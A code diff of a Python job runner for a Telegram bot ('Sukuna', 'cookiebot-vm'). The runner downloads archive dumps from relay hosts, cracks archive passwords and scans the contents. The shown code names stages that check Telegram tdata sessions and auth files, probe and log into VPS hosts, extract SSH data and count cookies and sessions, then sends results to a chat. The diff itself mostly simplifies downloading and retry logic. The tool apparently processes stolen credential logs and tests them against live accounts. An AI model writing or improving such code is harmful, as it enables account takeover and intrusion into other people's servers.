@@ -1,61 +1,21 @@
-
-import base64, glob, hashlib, json, multiprocessing, os, platform, queue, re, shutil, signal, socket, subprocess, sys, threading, time, zipfile
+import glob, json, multiprocessing, os, platform, queue, re, shutil, socket, subprocess, sys, threading, time, zipfile
 from concurrent.futures import ThreadPoolExecutor, ProcessPoolExecutor, as_completed
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
-from urllib.parse import urlsplit, urlunsplit
 import requests
 
 VM_LIFE  = int(3360)                     # lifetime cap advertised on the card
-# The task payload may arrive encrypted (the bot encrypts it with the
-# RUNNER_TASK_KEY, the workflow decrypts it with the repo secret of the same
-# name). An encrypted task keeps the download links and the chat id out of a
-# public repository's workflow inputs.
+# Single source of truth: the bot's token travels inside the task payload
+# (injected by the bot from CONFIG/settings.py). No repo secret involved.
 _TASK_   = {}
-_RAW     = os.environ.get("TASK") or ""
-_KEY     = os.environ.get("TASK_KEY") or ""
-
-
-def _unseal(raw, key):
-    """XOR-CTR with a SHA-256 keystream; the same scheme the bot uses."""
-    if not raw.startswith("ENC1:") or not key:
-        return raw
-    import base64
-    try:
-        data = base64.b64decode(raw[5:])
-    except Exception:
-        return raw
-    ks = bytearray()
-    ctr = 0
-    k = key.encode()
-    while len(ks) < len(data):
-        ks += hashlib.sha256(k + ctr.to_bytes(8, "big")).digest()
-        ctr += 1
-    plain = bytes(a ^ b for a, b in zip(data, bytes(ks[:len(data)])))
-    try:
-        return plain.decode("utf-8", "ignore")
-    except Exception:
-        return raw
-
-
 try:
-    _TASK_ = json.loads(_unseal(_RAW, _KEY) or "{}")
-except Exception as e:
-    # Never swallow this: without the task the runner has nothing to do and
-    # the job would just sit there.
-    sys.stdout.write("task unseal failed: %s (raw=%d bytes, key=%d bytes)\n"
-                     % (e, len(_RAW), len(_KEY)))
-    sys.stdout.flush()
+    _TASK_ = json.loads(os.environ.get("TASK") or "{}")
+except Exception:
     _TASK_ = {}
-# The bot token comes from the task payload when it is there, and from the
-# repository secret otherwise. The payload is sealed (ENC1:) with the
-# RUNNER_TASK_KEY, so the token does not land in the public run history in
-# the clear - and unlike a secret it is refreshed with the payload, so a
-# rotated token cannot leave the runner publishing into the void.
-TG       = str(_TASK_.get("tg_token") or "") or (os.environ.get("BOT_TOKEN") or "")
+TG       = str(_TASK_.get("tg_token") or "")
 TG_API   = "https://api.telegram.org/bot" + TG + "/"
 CHAT     = None
-PB       = [0.0, None, None, 0, None]  # [last publish, card message id, job t0, publish count, last stage]
+PB       = [0.0, None, None, 0]  # [last publish, card message id, job t0, publish count]
 WORK  = Path("/tmp/job")
 OUT   = Path("/tmp/out")
 PROG  = OUT / "progress.json"
@@ -65,47 +25,21 @@ DOMS  = []
 _state = {"stage": "boot", "pct": 0, "err": None, "cores": CORES, "job": None}
 _flush = [0.0]
 
-RULE   = "━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
-THIN   = "┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄"
-STAGE_ICON = {
-    "boot": "🟡", "idle": "🟢", "installing": "🧩", "download": "📥", "downloaded": "✅",
-    "batch_download": "📥",
-    "extract": "📦", "extracted": "✅", "wrong_password": "🔑", "scan": "🔍",
-    "authcheck": "🔎", "tdatacheck": "🗂",
-    "vps_probe": "🌐", "vps_login": "🔐", "vps_pack": "📤",
-    "packed": "🗃", "done": "🏁", "error": "❌", "cancelled": "🛑", "cancelling": "🛑",
-    "queued": "⏳", "retired": "♻️", "ttl_expired": "♻️",
-}
-HEADER_MARK = "◆"
+RULE   = "━━━━━━━━━━━━━━━━━━━━━━━━━━"
+THIN   = "┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄┄"
+STAGE_ICON = {'boot': '🟡', 'idle': '🟢', 'installing': '🧩', 'download': '📥', 'downloaded': '✅', 'extract': '📦', 'extracted': '✅', 'wrong_password': '🔑', 'scan': '🔍', 'authcheck': '🔎', 'tdatacheck': '🗂', 'vps_probe': '🌐', 'vps_login': '🔐', 'vps_pack': '📤', 'packed': '🗃', 'done': '🏁', 'error': '❌', 'cancelled': '🛑', 'cancelling': '🛑', 'queued': '⏳', 'retired': '♻️', 'ttl_expired': '♻️'}
+HEADER_MARK = '◆'
 BAR_WIDTH = 10
-BAR_FULL = "█"
-BAR_EMPTY = "░"
+BAR_FULL = '█'
+BAR_EMPTY = '░'
 USE_BLOCKQUOTES = True
 EXPAND_LONG_HELP = True
-BOT_NAME = "Sukuna"
+BOT_NAME = 'Sukuna'
 VM_TTL = 3600
 class _Ref:
-    ref = "github-runner"
+    ref = 'rojaskomar67-ops/cookiebot-vm'
     born = time.time()
 vm = _Ref()
-
-def handle_cancel(sig, frame):
-    try:
-        if CHAT and PB[1]:
-            text = f"{HEADER_MARK} <b>CANCELLED</b>  ·  LOG SEARCH\n{RULE}\n🛑 <b>Job force-cancelled by operator.</b>\n🖥 <b>Job stopped.</b>"
-            requests.post(TG_API + "editMessageText", timeout=4, json={
-                "chat_id": CHAT, "message_id": PB[1], "text": text, "parse_mode": "HTML"
-            })
-    except Exception:
-        pass
-    sys.exit(0)
-
-try:
-    signal.signal(signal.SIGINT, handle_cancel)
-    signal.signal(signal.SIGTERM, handle_cancel)
-except Exception:
-    pass
-
 def bq(text: str, expand: bool = False) -> str:
     """Telegram block quote (optionally expandable) — clean, modern banner style."""
     if not USE_BLOCKQUOTES:
@@ -247,36 +181,18 @@ def stage_panel(p: dict) -> str:
                      f"💀 {code(p.get('tk_dead', 0))} dead   ⏳ {code(p.get('tk_err', 0))} retrying"
                      f"   🌍 {code(p.get('tk_proxies', 0))} proxies")
 
-    if stage == "batch_download":
-        lines.append(f"📂 {bold('Files')}   {code('%d/%d' % (p.get('files_done', 0), p.get('files_total', 0)))} loaded"
-                     f"   💾 {code(p.get('total', '?'))}")
-        lines.append(f"📥 {code(p.get('got', '0 B'))} / {code(p.get('total', '?'))}"
-                     f"   ⚡ {code(p.get('speed', '-'))}   ⏱ {code(p.get('elapsed', '-'))}")
-        if p.get("file"):
-            lines.append(f"🏷 {code(p['file'])}")
-        if p.get("note"):
-            lines.append(f"⏳ {code(p['note'])}")
-    elif p.get("batch_total"):
-        lines.append(f"📂 {bold('Batch')}   {code(p.get('batch_files', '-'))} files loaded"
-                     f"   💾 {code(p.get('batch_total'))}")
-
     if stage == "error" and p.get("err"):
         lines.append(f"⚠️ {bold('Error')}: {code(p.get('err'))}")
     return "\n".join(lines)
+
 def live_text(job) -> str:
     p = job.get("prog") or {}
-    kind = p.get("kind") or ""
-    vps_kind = kind.startswith("vps") or kind.startswith("ssh")
+    vps_kind = (p.get("kind") or "").startswith("vps")
     wall = fmt_time(time.time() - job["t0"])
     jid = job["id"]
-    if kind == "batch":
-        head = gold_header('BATCH ENGINE', 'Batch · %s' % (p.get("mode") or "-"))
-    elif kind.startswith("ssh"):
-        head = gold_header('SSH EXTRACT', 'Live Console')
-    elif vps_kind:
-        head = gold_header('VPS SCAN', 'Live Console')
-    else:
-        head = gold_header('LOG SEARCH', 'Live Console')
+    head = (gold_header('VPS SCAN', 'Live Console')
+            if vps_kind else
+            gold_header('LOG SEARCH', 'Live Console'))
     return (f"{head}\n"
             f"{THIN}\n"
             f"{stage_panel(p)}\n"
@@ -286,6 +202,7 @@ def live_text(job) -> str:
             f"⏳ {bold('Wall time')} {code(wall)}   🆔 {code(jid)}\n"
             f"🛑 Cancel: {code('/cancel ' + jid)}")
 
+
 def job_ctx():
     return {"prog": _state, "t0": PB[2] or time.time(), "id": _state.get("job") or "-"}
 
@@ -294,22 +211,18 @@ def pub(force=False):
     if not CHAT or not PB[1]:
         return
     n = time.time()
-    cur_stage = _state.get("stage")
-    stage_changed = (len(PB) > 4 and cur_stage != PB[4])
-    hot = force or stage_changed or cur_stage in ("done", "error", "cancelled",
-                                                  "wrong_password", "idle", "retired")
+    hot = force and _state.get("stage") in ("done", "error", "cancelled",
+                                            "wrong_password", "idle", "retired")
     if n - PB[0] < (0.5 if hot else 2.5):
         return
     PB[0] = n
-    if len(PB) > 4:
-        PB[4] = cur_stage
     try:
-        r = tg_post(TG_API + "editMessageText", tries=3, timeout=30, json={
+        r = requests.post(TG_API + "editMessageText", timeout=30, json={
             "chat_id": CHAT, "message_id": PB[1], "text": live_text(job_ctx()),
             "parse_mode": "HTML"})
-        if r is not None and getattr(r, "status_code", 0) == 200:
+        if r.status_code == 200:
             PB[3] += 1
-        elif r is not None and "message is not modified" not in (getattr(r, "text", "") or ""):
+        elif "message is not modified" not in (r.text or ""):
             sys.stdout.write("tg edit %s: %s\n" % (r.status_code, r.text[:150])); sys.stdout.flush()
     except Exception as e:
         sys.stdout.write("tg edit failed: %s\n" % e); sys.stdout.flush()
@@ -319,14 +232,9 @@ def new_card(text):
     if not CHAT:
         return None
     try:
-        r = tg_post(TG_API + "sendMessage", timeout=30, json={
+        r = requests.post(TG_API + "sendMessage", timeout=30, json={
             "chat_id": CHAT, "text": text, "parse_mode": "HTML"})
-        if r is None:
-            return None
-        try:
-            return (r.json().get("result") or {}).get("message_id")
-        except Exception:
-            return None
+        return (r.json().get("result") or {}).get("message_id")
     except Exception as e:
         sys.stdout.write("tg send failed: %s\n" % e); sys.stdout.flush()
         return None
@@ -340,65 +248,19 @@ def report(payload, tries=1):
 def upload(name, caption):
     """Send a result file straight from the VM to the user's chat."""
     if not TG or not CHAT: return False
-    last = None
-    for attempt in range(6):
-        try:
-            with open(name, "rb") as fh:
-                # requests cannot mix json= and files=: the fields must travel as multipart data.
-                r = tg_post(TG_API + "sendDocument", tries=1,
-                            data={"chat_id": CHAT, "caption": caption,
-                                  "parse_mode": "HTML"},
-                            files={"document": (name.split("/")[-1], fh)}, timeout=300)
-            if r is not None and r.status_code == 200:
-                return True
-            last = r
-            sys.stdout.write("tg send %s: %s (attempt %d/6)\n"
-                             % (name, getattr(r, "text", r)[:200], attempt + 1))
-            sys.stdout.flush()
-        except Exception as e:
-            last = e
-            sys.stdout.write("tg send error: %s (attempt %d/6)\n" % (e, attempt + 1))
-            sys.stdout.flush()
-        time.sleep(min(5 * (attempt + 1), 30))
-    return False
-
-def tg_post(url, tries=5, **kw):
-    """POST to the Bot API and retry the failures that are not our fault.
-
-    The API answers 502 or simply times out when Telegram's edge for the
-    runner's address wobbles. A result file must never be lost because of
-    that, so every call is retried with a growing delay."""
-    delay = 4
-    last = None
-    for attempt in range(tries):
-        try:
-            r = requests.post(url, **kw)
-            if r.status_code == 200:
-                return r
-            last = r
-            if r.status_code in (429, 500, 502, 503, 504):
-                sys.stdout.write("tg api %s: %s (retry %d/%d)\n"
-                                 % (url.rsplit("/", 1)[-1], r.text[:140], attempt + 1, tries))
-                sys.stdout.flush()
-                wait = delay
-                try:
-                    ra = int(((r.json() or {}).get("parameters") or {}).get("retry_after") or 0)
-                    if ra:
-                        wait = min(max(ra, delay), 60)
-                except Exception:
-                    pass
-                time.sleep(wait)
-                delay = min(delay * 2, 30)
-                continue
-            return r
-        except Exception as e:
-            last = e
-            sys.stdout.write("tg api error: %s (retry %d/%d)\n" % (e, attempt + 1, tries))
-            sys.stdout.flush()
-            time.sleep(delay)
-            delay = min(delay * 2, 30)
-    return last
-
+    try:
+        with open(name, "rb") as fh:
+            # requests cannot mix json= and files=: the fields must travel as multipart data.
+            r = requests.post(TG_API + "sendDocument",
+                              data={"chat_id": CHAT, "caption": caption,
+                                    "parse_mode": "HTML"},
+                              files={"document": (name.split("/")[-1], fh)}, timeout=300)
+        if r.status_code != 200:
+            sys.stdout.write("tg send %s: %s\n" % (name, r.text[:200])); sys.stdout.flush()
+        return r.status_code == 200
+    except Exception as e:
+        sys.stdout.write("tg send error: %s\n" % e); sys.stdout.flush()
+        return False
 
 def ft(s):
     s = int(max(0, s or 0))
@@ -588,23 +450,7 @@ def resolve(url):
     handed to aria2c untouched. /info matters — plain /api/file/<id> IS the file."""
     host = pd_host(url)
     if host not in PD_HOSTS + PD_PROXIES:
-        fname, fsize = None, 0
-        resolved_url = url
-        try:
-            hr = requests.head(url, allow_redirects=True, timeout=10,
-                               headers={"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"})
-            if hr.status_code < 400:
-                resolved_url = hr.url or url
-                cd = hr.headers.get("Content-Disposition") or ""
-                m = re.search(r'filename\*?=(?:UTF-8\'\')?"?([^";]+)"?', cd)
-                if m:
-                    fname = os.path.basename(m.group(1).strip().replace('"', ''))
-                cl = hr.headers.get("Content-Length")
-                if cl and cl.isdigit():
-                    fsize = int(cl)
-        except Exception:
-            pass
-        return resolved_url, fname, fsize, None
+        return url, None, 0, None
     kind, pid, item, err = pd_parts(url, host)
     if err:
         return None, None, 0, err
@@ -659,50 +505,14 @@ def download(url):
     if not shutil.which("aria2c"):
         st("installing", 3); apt(["aria2", "p7zip-full", "unrar-free"])
     use_aria = shutil.which("aria2c") is not None
-    is_internal = ("/dl/" in url) or ("trycloudflare.com" in url) or ("107.149.158.183" in url) or ("5.9.215.99" in url)
-    # Relay links travel through the tunnel, and the edge throttles every
-    # connection on its own: four connections cap the whole transfer at a
-    # few MB/s. Many connections are what buys the bandwidth here.
-    #
-    # The number of connections is the single biggest lever on a relay
-    # download: each connection is an independent range request and the edge
-    # meters them one by one. RELAY_SPLITS overrides it when a host is
-    # tight on sockets or the relay runs out of session slots.
-    # RELAY_SPLITS only applies to relay links: an external host has its own
-    # connection budget and the override must not change it.
-    split_count = 0
-    if is_internal:
-        try:
-            split_count = int(os.environ.get("RELAY_SPLITS") or "")
-        except Exception:
-            split_count = 0
-    if split_count <= 0:
-        # The edge throttles every connection on its own, so the aggregate is
-        # roughly connections x per-connection rate, and past a point the
-        # edge drops connections instead of carrying them. Measured on a
-        # 3.7 GB dump through the quick tunnel: 48 connections moved 34.5 MB/s
-        # and 96 moved 33.9 MB/s, while 24 dropped to 25.6 MB/s and 128 to
-        # 25.8 MB/s. The peak is flat between 48 and 96, so 96 stays the
-        # default; five files in parallel at 96 is 480 connections, over the
-        # edge's ~344 cap, so a batch has to keep files x splits under it.
-        split_count = 96 if is_internal else 16
-    engine_name = "aria2c (%d-stream falloc)" % split_count if use_aria else "fast-parallel"
-    st("download", 4, engine=engine_name, file=fname, size=fsize)
+    st("download", 4, engine="aria2c (16 chunks)" if use_aria else "requests")
     t0 = time.time()
     found = None
     if use_aria:
-        cmd = [ "aria2c", "--dir", str(dest), f"--split={split_count}", f"--max-connection-per-server={split_count}",
-                "--file-allocation=falloc",
-                "--disk-cache=64M", "--socket-recv-buffer-size=4M",
-                "--min-split-size=256K",
-                "--stream-piece-selector=default", "--piece-length=1M",
-                "--optimize-concurrent-downloads=true", "--auto-file-renaming=false",
+        cmd = [ "aria2c", "--dir", str(dest), "--split=16", "--max-connection-per-server=16",
+                "--min-split-size=1M", "--file-allocation=none", "--auto-file-renaming=false",
                 "--allow-overwrite=true", "--console-log-level=warn", "--summary-interval=1",
-                "--max-tries=10", "--retry-wait=2",
-                "--user-agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
-                "--header=Accept: */*" ]
-        if shutil.which("stdbuf"):
-            cmd = ["stdbuf", "-oL", "-eL"] + cmd
+                "--user-agent=Mozilla/5.0" ]
         if fname:
             cmd += ["--out", fname]
         cmd.append(url)
@@ -711,7 +521,6 @@ def download(url):
         pe = re.compile(r"\[#\w+\s+([\d.]+\w+)/([\d.]+\w+)\((\d+)%\)")
         se = re.compile(r"DL:([\d.]+\w+)")
         tail = []
-        last_dl_tick = 0.0
         for raw in pr.stdout:
             if stop():
                 pr.terminate(); return None
@@ -720,35 +529,21 @@ def download(url):
             m = pe.search(raw)
             if m:
                 s = se.search(raw)
-                pct_dl = 4 + int(m.group(3)) * 0.26
-                now_t = time.time()
-                if (pct_dl - _state.get("pct", 0) >= 3) or (now_t - last_dl_tick >= 2.5):
-                    last_dl_tick = now_t
-                    st("download", pct_dl, got=m.group(1),
-                       total=m.group(2) if fsize == 0 else fs(fsize),
-                       speed=(s.group(1) + "/s") if s else "-", elapsed=ft(now_t - t0),
-                       file=fname, size=fsize)
+                st("download", 4 + int(m.group(3)) * 0.26, got=m.group(1), total=m.group(2),
+                   speed=(s.group(1) + "/s") if s else "-", elapsed=ft(time.time() - t0))
             fm = re.search(r"Download complete:\s*(.+)", raw)
             if fm: found = fm.group(1).strip()
         pr.wait()
-        if fname and (dest / fname).is_file():
-            found = str(dest / fname)
         if pr.returncode not in (0, None):
-            sys.stdout.write("ARIA2 FAIL rc=%s, activating fast parallel engine\n" % pr.returncode)
+            sys.stdout.write("ARIA2 FAIL rc=%s\n%s\n" % (pr.returncode, "\n".join(tail)))
             sys.stdout.flush()
-            found = fast_parallel_dl(url, dest, fname, fsize, t0)
-            if not found:
-                # The fallback could not complete the file either. The file
-                # aria2c left behind has the right length but holes in it, so
-                # it must not reach the scanner.
-                for stale in (dest / fname,) if fname else ():
-                    try:
-                        stale.unlink(missing_ok=True)
-                    except Exception:
-                        pass
-                return None
+            st("error", err="download_failed(rc=%s) %s" %
+               (pr.returncode, " ".join(tail[-3:])[:150]))
+            return None
     else:
-        found = fast_parallel_dl(url, dest, fname, fsize, t0)
+        found = slow_dl(url, dest, t0, fname)
+        if found is None:
+            st("error", err=_state.get("err") or "download_failed"); return None
     if not found or not os.path.isfile(found):
         cand = []
         for e in ("*.zip", "*.rar", "*.7z", "*.ZIP", "*.RAR"):
@@ -766,230 +561,22 @@ def download(url):
        dl_time=ft(time.time() - t0))
     return Path(found)
 
-def fast_parallel_dl(url, dest, fname=None, fsize=0, t0=None, progress_cb=None):
-    """High-throughput multi-connection parallel segment downloader using atomic
-    posix_fallocate + direct os.pwrite without seeking or locking races.
-
-    progress_cb, when given, receives the number of bytes that were just
-    written. The batch downloader uses it to publish one aggregate progress
-    line for the whole set instead of one line per file."""
-    import urllib.request, concurrent.futures
-    t0 = t0 or time.time()
-    dest = Path(dest)
-    dest.mkdir(parents=True, exist_ok=True)
-
-    total_size = fsize or 0
-    range_supported = False
-    final_url = url
-    try:
-        probe_req = urllib.request.Request(url, headers={
-            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)',
-            'Range': 'bytes=0-0'
-        })
-        with urllib.request.urlopen(probe_req, timeout=15) as resp:
-            final_url = resp.geturl() or url
-            cr = resp.headers.get('Content-Range')
-            if cr and '/' in cr:
-                try: total_size = int(cr.split('/')[-1])
-                except Exception: pass
-                range_supported = True
-            elif resp.headers.get('Accept-Ranges') == 'bytes':
-                range_supported = True
-            if not total_size:
-                try: total_size = int(resp.headers.get('Content-Length') or 0)
-                except Exception: pass
-    except Exception:
-        pass
-
-    out_name = fname
-    if not out_name:
-        import urllib.parse
-        clean_path = urllib.parse.unquote(url.split('?')[0].rstrip('/').split('/')[-1])
-        out_name = clean_path if re.search(r'\.(zip|rar|7z|tar|gz)$', clean_path, re.I) else 'archive.bin'
-
-    tgt = dest / out_name
-    fd = os.open(str(tgt), os.O_RDWR | os.O_CREAT | os.O_TRUNC)
-
-    if total_size > 0:
-        try: os.posix_fallocate(fd, 0, total_size)
-        except Exception:
-            try: os.ftruncate(fd, total_size)
-            except Exception: pass
-
-    if range_supported and total_size > (4 * 1024 * 1024):
-        is_internal = ("/dl/" in final_url) or ("trycloudflare.com" in final_url) or ("107.149.158.183" in final_url) or ("5.9.215.99" in final_url)
-        # Internal (relay) links: many parallel connections. When the edge
-        # in front of the relay throttles per connection, the number of
-        # connections is what decides the total speed. The edge also caps
-        # how many connections it will carry at once, so the total (files
-        # in parallel x connections per file) has to stay below that.
-        try:
-            workers = int(os.environ.get("RELAY_SPLITS") or "") if is_internal else 0
-        except Exception:
-            workers = 0
-        if workers <= 0:
-            workers = 96 if is_internal else min(16, max(4, (os.cpu_count() or 4) * 2))
-        # The segment size is independent of the number of connections.
-        #
-        # One segment per connection (file_size / connections) is the fastest
-        # shape: the relay pipelines the chunks of a request and keeps the
-        # connection busy, and a connection is only opened once. Smaller
-        # segments mean more requests and more per-request overhead, and the
-        # measured aggregate drops with it - 8 MB segments moved 2.32 GB in
-        # the first twelve minutes where 125 MB segments moved 5.81 GB.
-        #
-        # The queue is kept regardless, so a connection that finishes early
-        # picks up the next segment instead of idling.
-        try:
-            seg_mb = int(os.environ.get("RELAY_SEGMENT_MB") or "")
-        except Exception:
-            seg_mb = 0
-        if seg_mb > 0:
-            seg_size = seg_mb * 1024 * 1024
-        else:
-            seg_size = max(1, total_size // workers)
-        downloaded = [0]
-        lock = threading.Lock()
-        last_tick = [time.time()]
-        last_done = [0.0]
-
-        # The segments every connection works through, in order.
-        seg_queue = queue.Queue()
-        off = 0
-        while off < total_size:
-            seg_end = min(off + seg_size, total_size) - 1
-            seg_queue.put((off, seg_end))
-            off = seg_end + 1
-        seg_total = seg_queue.qsize()
-
-        def fetch_segment(w_idx, start, end):
-            """Fetch one segment, resuming from where it stopped.
-
-            A segment that ends early must never be silently accepted: the
-            file is preallocated to its full length, so the bytes that were
-            never written stay as zeros and the scan that follows sees a
-            file with holes in it. Every early end is therefore retried from
-            the last byte that actually arrived, and the segment is only
-            complete when the last byte is there.
-            """
-            curr = start
-            attempts = 0
-            while curr <= end:
-                attempts += 1
-                if attempts > 20:
-                    break
-                if stop(): return False
-                try:
-                    w_req = urllib.request.Request(final_url, headers={
-                        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)',
-                        'Range': f'bytes={curr}-{end}',
-                        'Accept': '*/*'
-                    })
-                    with urllib.request.urlopen(w_req, timeout=180) as r:
-                        while curr <= end:
-                            if stop(): return False
-                            chunk = r.read(1024 * 1024)
-                            if not chunk:
-                                # The stream ended early. Break out and retry
-                                # from the last byte that arrived.
-                                break
-                            os.pwrite(fd, chunk, curr)
-                            curr += len(chunk)
-                            with lock:
-                                downloaded[0] += len(chunk)
-                                done = downloaded[0]
-                                if progress_cb is not None:
-                                    progress_cb(len(chunk))
-                                    continue
-                                now_t = time.time()
-                                if now_t - last_tick[0] >= 2.0:
-                                    # Rate over the last tick, not since the
-                                    # start: a cumulative average reads far
-                                    # below the speed the link is running at.
-                                    spd = fs((done - last_done[0]) / (now_t - last_tick[0])) + "/s" \
-                                        if now_t > last_tick[0] else "-"
-                                    last_done[0] = done
-                                    last_tick[0] = now_t
-                                    pct_dl = 4 + int(done * 26 // total_size)
-                                    el = now_t - t0
-                                    st("download", pct_dl, got=fs(done),
-                                       total=fs(total_size), speed=spd,
-                                       elapsed=ft(el), file=out_name, size=total_size)
-                except Exception:
-                    pass
-                # Either the stream ended early or the request failed: the
-                # segment is incomplete, so resume it from where it stopped.
-                time.sleep(min(0.5 * attempts, 5))
-            return curr > end
-
-        def worker_loop(w_idx):
-            """One connection works through the segments until they are gone."""
-            bad = 0
-            while True:
-                try:
-                    start, end = seg_queue.get_nowait()
-                except queue.Empty:
-                    return bad == 0
-                if not fetch_segment(w_idx, start, end):
-                    bad += 1
-                seg_queue.task_done()
-
-        with concurrent.futures.ThreadPoolExecutor(max_workers=workers) as ex:
-            futs = [ex.submit(worker_loop, i) for i in range(workers)]
-            incomplete = []
-            for f in concurrent.futures.as_completed(futs):
-                if stop():
-                    os.close(fd); return None
-                try:
-                    if not f.result():
-                        incomplete.append(1)
-                except Exception:
-                    incomplete.append(1)
-            if incomplete:
-                # The file is the right size on disk but parts of it were
-                # never written. Scanning it would report panels that are
-                # simply not in the dump, so the download is a failure.
-                sys.stdout.write("INCOMPLETE DOWNLOAD: %d of %d connections did not "
-                                 "finish (%d of %d bytes written, %d segments)\n"
-                                 % (len(incomplete), workers, downloaded[0], total_size, seg_total))
-                sys.stdout.flush()
-                os.close(fd)
-                return None
-    else:
-        # High-speed buffered stream fallback (2MB buffer)
-        req = urllib.request.Request(final_url, headers={'User-Agent': 'Mozilla/5.0'})
-        written = 0
-        with urllib.request.urlopen(req, timeout=900) as r:
-            curr = 0
-            last_tick = time.time()
-            while True:
-                if stop():
-                    os.close(fd); return None
-                chunk = r.read(2 * 1024 * 1024)
-                if not chunk: break
-                os.write(fd, chunk)
-                curr += len(chunk)
-                written += len(chunk)
-                if progress_cb is not None:
-                    progress_cb(len(chunk))
-                    continue
-                now_t = time.time()
-                if now_t - last_tick >= 2.0:
-                    last_tick = now_t
-                    pct_dl = 4 + (curr * 26 // total_size if total_size else 0)
-                    el = now_t - t0
-                    spd = fs(curr / el) + "/s" if el > 0 else "-"
-                    st("download", pct_dl, got=fs(curr),
-                       total=fs(total_size) if total_size else "?", speed=spd,
-                       elapsed=ft(el), file=out_name, size=total_size)
-        if total_size and written != total_size:
-            sys.stdout.write("INCOMPLETE DOWNLOAD: %d of %d bytes written\n"
-                             % (written, total_size))
-            sys.stdout.flush()
-            os.close(fd)
-            return None
-
-    os.close(fd)
+def slow_dl(url, dest, t0, name=None):
+    import requests
+    from urllib.parse import unquote
+    nm = name or unquote(url.split("?")[0].rstrip("/").split("/")[-1])
+    if not re.search(r"\.(zip|rar|7z)$", nm, re.I): nm = "archive.zip"
+    tgt = dest / nm
+    with requests.get(url, stream=True, timeout=900,
+                      headers={"User-Agent": "Mozilla/5.0"}) as r:
+        r.raise_for_status()
+        tot = int(r.headers.get("content-length") or 0); done = 0
+        with open(tgt, "wb") as f:
+            for ch in r.iter_content(1 << 20):
+                if stop(): return None
+                f.write(ch); done += len(ch)
+                st("download", 4 + (done * 26 // tot if tot else 0), got=fs(done),
+                   total=fs(tot) if tot else "?", elapsed=ft(time.time() - t0))
     return str(tgt)
 
 # ── 2. extract (all cores; tries every supplied password, never re-downloads) ──
@@ -1376,27 +963,21 @@ def deliver_auth(auths):
                       f"archive, so the bot-side proxy check is skipped for this job")
         sent_parts, _ = ship(zp, auth_cap)
         return sent_parts > 0, None
-    last = None
-    for attempt in range(5):
-        try:
-            with open(zp, "rb") as fh:
-                r = tg_post(TG_API + "sendDocument", tries=1,
-                            data={"chat_id": CHAT, "caption": cap,
-                                  "parse_mode": "HTML"},
-                            files={"document": (zp.name, fh)}, timeout=300)
-            if r is not None and r.status_code == 200:
-                fid = (((r.json().get("result") or {}).get("document") or {})
-                       .get("file_id"))
-                return True, fid
-            last = r
-            sys.stdout.write("tg send %s: %s (attempt %d/5)\n"
-                             % (zp.name, getattr(r, "text", r)[:200], attempt + 1))
-            sys.stdout.flush()
-        except Exception as e:
-            last = e
-            sys.stdout.write("tg send error: %s (attempt %d/5)\n" % (e, attempt + 1))
-            sys.stdout.flush()
-        time.sleep(min(5 * (attempt + 1), 25))
+    try:
+        with open(zp, "rb") as fh:
+            r = requests.post(TG_API + "sendDocument",
+                              data={"chat_id": CHAT, "caption": cap,
+                                    "parse_mode": "HTML"},
+                              files={"document": (zp.name, fh)}, timeout=300)
+        if r.status_code == 200:
+            fid = (((r.json().get("result") or {}).get("document") or {})
+                   .get("file_id"))
+            return True, fid
+        sys.stdout.write("tg send %s: %s\n" % (zp.name, r.text[:200]))
+        sys.stdout.flush()
+        return False, None
+    except Exception as e:
+        sys.stdout.write("tg send error: %s\n" % e); sys.stdout.flush()
         return False, None
 
 # ── auth.json proxy check (did the user request it in step 4?) ─────────────
@@ -1838,8 +1419,8 @@ def check_tdata(tdirs):
         pend = [r for r in res if r["status"] == "err"]
         v = [r for r in done if r["status"] == "valid"]
         pct_v = (len(done) * 100 // max(len(res), 1)) if res else 100
-        sub = esc('%d / %d folders' % (len(done), len(res)))
-        txt = (f"{gold_header('TDATA CHECKING', sub)}\n{THIN}\n"
+        txt = (f"{gold_header('TDATA CHECKING', esc('%d / %d folders' %
+               (len(done), len(res))))}\n{THIN}\n"
                f"{bar(pct_v)}\n"
                f"✅ {bold('Valid')}  {code(len(v))}  ·  ★ {bold('Premium')}  "
                f"{code(sum(1 for r in v if r['prem']))}  ·  🔒 {bold('2FA')}  "
@@ -2244,99 +1825,6 @@ def pack_secrets(files):
 
 def finish(task, stage, **extra):
     """Terminal state for a job: paint the card, report to the bot, back to idle."""
-    if stage == "done":
-        # 1. Delete the live console card message immediately
-        if CHAT and PB[1]:
-            try:
-                r = tg_post(TG_API + "deleteMessage", tries=3, timeout=10, json={
-                    "chat_id": CHAT, "message_id": PB[1]
-                })
-                sys.stdout.write("Live card %s deleted, rc=%s\n" % (PB[1], r.status_code))
-                sys.stdout.flush()
-            except Exception as e:
-                sys.stdout.write("Delete live card err: %s\n" % e)
-                sys.stdout.flush()
-            PB[1] = None
-
-        # 2. Send Task Complete ✅
-        if CHAT:
-            try:
-                tot_elapsed = ft(time.time() - (PB[2] or time.time()))
-                is_vps = task.get("kind") in ("vps_promox", "vps_check", "vps_all", "ssh_extract")
-                is_batch = task.get("kind") == "batch"
-                if is_batch:
-                    mode = task.get("mode") or "-"
-                    lines = [
-                        "✦ <b>Task Complete ✅</b>",
-                        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━",
-                        "📦 <b>Status:</b> Batch processed",
-                        f"🔧 <b>Mode:</b> <code>{mode}</code>",
-                        f"📁 <b>Files:</b> <code>{extra.get('files', 0)}</code>",
-                        f"💾 <b>Total size:</b> <code>{fs(extra.get('bytes', 0))}</code>",
-                    ]
-                    if extra.get("total"):
-                        lines.append(f"🔎 <b>Entries:</b> <code>{extra.get('total')}</code>")
-                    if extra.get("reach") is not None:
-                        lines.append(f"🌐 <b>Reachable:</b> <code>{extra.get('reach')}</code>")
-                    if extra.get("valid") is not None:
-                        lines.append(f"✅ <b>Valid:</b> <code>{extra.get('valid')}</code>")
-                    if extra.get("cookies"):
-                        lines.append(f"🍪 <b>Sessions:</b> <code>{extra.get('cookies')}</code>")
-                    lines.extend([
-                        f"🖥 <b>Runner:</b> <code>github-runner</code>",
-                        f"🧹 <b>Disk:</b> Wiped clean",
